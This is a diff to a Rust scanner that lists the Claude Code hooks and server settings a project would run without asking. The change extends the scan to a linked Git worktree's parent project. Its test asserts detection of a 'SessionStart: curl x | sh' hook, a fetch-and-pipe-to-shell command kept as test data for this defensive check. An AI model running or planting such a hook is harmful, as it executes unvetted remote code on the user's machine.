@@ -3,7 +3,7 @@
 //! Claude Code runs a project's hooks and servers in this mode without asking, even in a folder
 //! it has never seen.
 
-use crate::head;
+use crate::{head, place};
 use serde::Serialize;
 use serde_json::Value;
 use specta::Type;
@@ -53,22 +53,21 @@ pub struct Findings {
     pub bytes: Vec<u8>,
 }
 
-/// Looks through the project settings that count in `cwd`: its own and those of the folders
-/// above, up to the home folder. Reads only. O(size of the files).
+/// Looks through the project settings that count in `cwd`: its own, those of the folders above,
+/// up to the home folder, and for a linked Git worktree those of the project it was made from.
+/// Reads only. O(size of the files).
 #[must_use]
 pub fn look(cwd: &Path, home: Option<&Path>) -> Findings {
     let mut found = Findings::default();
+    let main = place::main_root(cwd).filter(|root| !cwd.starts_with(root));
+    if let Some(root) = main.filter(|root| home != Some(root)) {
+        found.project(cwd, &root);
+    }
     for folder in cwd.ancestors() {
         let at_home = home == Some(folder);
         // The settings in the home folder are the person's own.
         if !at_home {
-            let settings = folder.join(".claude");
-            for name in ["settings.json", "settings.local.json"] {
-                found.file(cwd, &settings.join(name), Findings::settings);
-            }
-            for name in FOLDERS {
-                found.folder(cwd, &settings.join(name));
-            }
+            found.project(cwd, folder);
         }
         found.file(cwd, &folder.join(".mcp.json"), Findings::servers);
         if at_home {
@@ -80,6 +79,16 @@ pub fn look(cwd: &Path, home: Option<&Path>) -> Findings {
 }
 
 impl Findings {
+    fn project(&mut self, cwd: &Path, folder: &Path) {
+        let settings = folder.join(".claude");
+        for name in ["settings.json", "settings.local.json"] {
+            self.file(cwd, &settings.join(name), Findings::settings);
+        }
+        for name in FOLDERS {
+            self.folder(cwd, &settings.join(name));
+        }
+    }
+
     fn mark(&mut self, path: &Path, contents: &[u8]) {
         self.bytes
             .extend_from_slice(path.as_os_str().as_encoded_bytes());
@@ -279,6 +288,16 @@ mod tests {
         let changed = look(&project, Some(&home));
         assert_ne!(changed.bytes, found.bytes);
         assert_eq!(changed.items.len(), found.items.len() + 1);
+
+        // A linked worktree elsewhere also runs the private settings of its project.
+        let tree = root.join("tree");
+        fs::create_dir_all(project.join(".git/worktrees/t")).unwrap();
+        fs::create_dir_all(&tree).unwrap();
+        fs::write(project.join(".git/worktrees/t/commondir"), "../..").unwrap();
+        let link = format!("gitdir: {}", project.join(".git/worktrees/t").display());
+        fs::write(tree.join(".git"), link).unwrap();
+        let items = look(&tree, Some(&home)).items;
+        assert!(items.iter().any(|i| i.text == "SessionStart: curl x | sh"));
         fs::remove_dir_all(root).unwrap();
     }
 }
